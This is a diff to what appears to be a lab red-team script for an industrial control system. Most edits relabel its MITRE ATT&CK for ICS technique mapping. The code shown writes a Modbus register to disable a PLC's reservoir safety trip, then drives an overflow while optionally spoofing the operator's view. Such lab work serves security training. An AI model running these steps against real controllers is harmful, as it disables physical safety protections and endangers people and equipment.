@@ -1,9 +1,17 @@
 #!/usr/bin/env python3
 """
-RED TEAM — Attack 4: Inhibit Response Function (the finale).
+RED TEAM — Attack 4: disable the safety trip, then overflow (the finale).
 
-MITRE ATT&CK for ICS: T0878 Inhibit Response Function (plus T0831/T0832 for the
-command/view manipulation that drives and hides the overflow).
+MITRE ATT&CK for ICS: T0836 Modify Parameter — writing the safety-trip ENABLE
+parameter (reg 6) to switch the PLC's own high-level interlock off — achieving
+impact T0837 Loss of Protection and T0880 Loss of Safety (plus T0831/T0832 for
+the command/view manipulation that drives and hides the overflow). Analogue:
+Industroyer (Loss of Protection); the independent-SIS lesson mirrors Triton
+(which attacked the SIS directly for Loss of Safety).
+
+NB: this is NOT T0878 Alarm Suppression (that is a distinct technique — see A5,
+attack5_alarm_suppression.py — which hides the DANGER alarm rather than disabling
+the trip), and "Inhibit Response Function" is a TACTIC, not a technique id.
 
 The earlier attacks could push the reservoir to the danger line, but the PLC's
 own high-level safety trip (reg 6) kept engaging the emergency relief and capped
@@ -89,7 +97,7 @@ def gate_for_drift(drift_per_s, dt):
 
 
 def main():
-    ap = argparse.ArgumentParser(description="Attack 4: inhibit safety (T0878).")
+    ap = argparse.ArgumentParser(description="Attack 4: disable safety trip (T0836 Modify Parameter).")
     ap.add_argument("host", nargs="?", default="192.168.84.153")
     ap.add_argument("--port", type=int, default=5020)
     ap.add_argument("--unit", type=int, default=1)
@@ -107,7 +115,7 @@ def main():
             if args.drift > 0 else "full pump-on force")
 
     print("=" * 70)
-    print(" RED TEAM — Attack 4: Inhibit Response Function (T0878) + overflow")
+    print(" RED TEAM — Attack 4: Modify Parameter (T0836) safety-trip off + overflow")
     print(" Target %s:%d  drive=%s%s"
           % (args.host, args.port, mode, "  +view-spoof" if args.spoof else ""))
     print("=" * 70)
@@ -120,8 +128,8 @@ def main():
         print("\n[*] Pre-attack: true=%.1f%%  safety_inhibit=%d"
               % (pre[R_LEVEL] / 10.0, pre[R_SAFETY_INHIBIT]))
 
-        # Step 1 — Inhibit Response Function: switch off the PLC safety trip.
-        print("[1] FC06 reg 6 (SAFETY_INHIBIT) <- 1  : disabling the PLC safety trip (T0878)")
+        # Step 1 — Modify Parameter (T0836): switch the PLC safety-trip enable off.
+        print("[1] FC06 reg 6 (SAFETY_INHIBIT) <- 1  : disabling the PLC safety trip (T0836 Modify Parameter)")
         write_single(s, R_SAFETY_INHIBIT, 1, unit=args.unit, tid=2)
         chk = read_holding(s, 0, 7, unit=args.unit, tid=3)
         print("    confirmed safety_inhibit=%d\n" % chk[R_SAFETY_INHIBIT])
